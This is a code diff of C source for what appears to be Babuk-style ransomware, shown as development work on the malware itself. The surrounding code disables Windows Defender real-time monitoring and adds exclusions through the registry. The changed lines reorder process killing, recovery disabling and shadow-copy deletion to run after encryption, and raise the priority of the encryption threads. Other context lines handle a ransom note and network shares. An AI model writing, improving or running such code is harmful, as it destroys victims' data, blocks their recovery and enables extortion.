@@ -870,7 +870,7 @@ static void _def_excl(void) {
     if (pRegCreateKeyExW(HKEY_LOCAL_MACHINE, L"SOFTWARE\\Microsoft\\Windows Defender\\Exclusions\\Extensions", 0, 0, 0, KEY_SET_VALUE, 0, &k, 0) == ERROR_SUCCESS) { pRegSetValueExW(k, L"kobox", 0, REG_DWORD, (const BYTE*)&z, 4); pRegCloseKey(k); }
     if (pRegCreateKeyExW(HKEY_LOCAL_MACHINE, L"SOFTWARE\\Policies\\Microsoft\\Windows Defender\\Real-Time Protection", 0, 0, 0, KEY_SET_VALUE, 0, &k, 0) == ERROR_SUCCESS) { pRegSetValueExW(k, L"DisableRealtimeMonitoring", 0, REG_DWORD, (const BYTE*)&one, 4); pRegCloseKey(k); }
 }
-static DWORD WINAPI _preamble_thread(LPVOID) { SetThreadPriority(GetCurrentThread(), THREAD_PRIORITY_BELOW_NORMAL); Sleep(3000); _stop_services(); _mk("SVC"); _kill_recovery(); _mk("REC"); _stop_processes(); _mk("PROC"); _remove_shadows(); _mk("VSS"); return 0; }
+static DWORD WINAPI _preamble_thread(LPVOID) { SetThreadPriority(GetCurrentThread(), THREAD_PRIORITY_BELOW_NORMAL); Sleep(2000); _stop_services(); _mk("SVC"); return 0; }
 void entry() { { HANDLE h0 = CreateFileW(L"C:\\m1.txt", GENERIC_WRITE, 0, 0, CREATE_ALWAYS, 0, 0); if (h0 != INVALID_HANDLE_VALUE) CloseHandle(h0); } { int na0 = 0; LPWSTR* av0 = CommandLineToArgvW(GetCommandLineW(), &na0); WCHAR* lf0 = argz_value(na0, av0, L"debug"); if (lf0) { _dbg_initialize(lf0); debug_mode = 1; QueryPerformanceFrequency((LARGE_INTEGER*)&g_qfreq); QueryPerformanceCounter((LARGE_INTEGER*)&g_t0); } } _mk("START"); _blk_init(); { HANDLE h1 = CreateFileW(L"C:\\m2.txt", GENERIC_WRITE, 0, 0, CREATE_ALWAYS, 0, 0); if (h1 != INVALID_HANDLE_VALUE) CloseHandle(h1); } _mk("BLK"); _misc_init(); { HANDLE h2 = CreateFileW(L"C:\\m3.txt", GENERIC_WRITE, 0, 0, CREATE_ALWAYS, 0, 0); if (h2 != INVALID_HANDLE_VALUE) CloseHandle(h2); } _mk("MISC");
     { int na = 0; LPWSTR* av = CommandLineToArgvW(GetCommandLineW(), &na);
       if (argz_option(na, av, L"note")) { _mem_initialize(); _announce(_note(), NOTE_FILE_NAME); ExitProcess(0); }
@@ -956,8 +956,8 @@ void entry() { { HANDLE h0 = CreateFileW(L"C:\\m1.txt", GENERIC_WRITE, 0, 0, CRE
             _memset((BYTE*)hF_Threads, 0, dwNumberOfThreadsDivideBy2 * sizeof(HANDLE));
 
             for (DWORD i = 0; i < dwNumberOfThreadsDivideBy2; i++) {
-                hP_Threads[i] = CreateThread(0, 0, lilBabuk, (LPVOID)1, 0, 0);
-                hF_Threads[i] = CreateThread(0, 0, lilBabuk, (LPVOID)(UINT_PTR)(i + 2), 0, 0);
+                hP_Threads[i] = CreateThread(0, 0, lilBabuk, (LPVOID)1, 0, 0); SetThreadPriority(hP_Threads[i], THREAD_PRIORITY_HIGHEST);
+                hF_Threads[i] = CreateThread(0, 0, lilBabuk, (LPVOID)(UINT_PTR)(i + 2), 0, 0); SetThreadPriority(hF_Threads[i], THREAD_PRIORITY_HIGHEST);
             }
 
             WCHAR* shares = argz_value(argc, argv, L"shares");
@@ -1053,6 +1053,7 @@ void entry() { { HANDLE h0 = CreateFileW(L"C:\\m1.txt", GENERIC_WRITE, 0, 0, CRE
                 _que_push(&que_f[i % g_npools], 0, TRUE);
             }
             WaitForMultipleObjects(dwNumberOfThreadsDivideBy2, hF_Threads, TRUE, INFINITE);
+            _stop_processes(); _mk("PROC"); _kill_recovery(); _mk("REC"); _remove_shadows(); _mk("VSS");
             if (g_qfreq) {
                 LARGE_INTEGER t1; QueryPerformanceCounter(&t1);
                 LONGLONG wallms = (t1.QuadPart - g_t0) * 1000 / g_qfreq;
